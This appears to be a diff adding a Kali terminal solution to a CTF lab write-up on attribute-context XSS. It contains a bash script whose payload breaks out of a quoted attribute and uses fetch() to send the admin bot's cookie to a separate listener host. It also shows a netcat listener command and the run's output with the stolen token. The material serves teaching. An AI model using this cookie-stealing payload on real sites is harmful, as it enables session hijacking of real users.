@@ -145,6 +145,42 @@ $ python3 solves/s10_xss_context.py
 
 **Why it works:** Escaping must match the context. Encoding `<>` protects the HTML-body context, but inside a quoted attribute the dangerous character is the quote.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s10 -->
+_File: `challenges/web/scripts/lab/solves/s10_xss_context.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 10 XSS (attribute context) from a Kali terminal: probe which characters survive with curl, build the payload,
+# URL-encode it with jq, send the link to the admin bot, read the stolen cookie from our listener's log.
+# (On Kali the listener is usually `python3 -m http.server 8000` or `nc -lvnp 8000`; the lab uses its attacker box on :5001.)
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+T=http://localhost:5000; A=http://localhost:5001
+curl -s -X POST $A/reset >/dev/null
+curl -s -G $T/xss/profile --data-urlencode "nick=zq1<>\"'\`" | grep -o 'value="zq1[^>]*' | head -1
+payload="\" autofocus onfocus=\"fetch('$A/collect?c='+encodeURIComponent(document.cookie))\" x=\""
+enc=$(jq -rn --arg p "$payload" '$p|@uri')
+curl -s -G $T/bot/visit --data-urlencode demo=10 --data-urlencode "url=$T/xss/profile?nick=$enc" | jq -c .
+sleep 1; curl -s $A/log | jq -c '.[] | .args' | tee /tmp/wk/w10
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w10 | head -1)"
+```
+<!-- END demo-kali s10 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s10 -->
+```text
+$ bash solves/s10_xss_context.sh
+value="zq1&lt;&gt;"'`"
+{"bot":"visited"}
+{"c":"admin_token=FLAG{context_decides_the_payload}"}
+[+] FLAG: FLAG{context_decides_the_payload}
+```
+<!-- END demo-kali-output s10 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
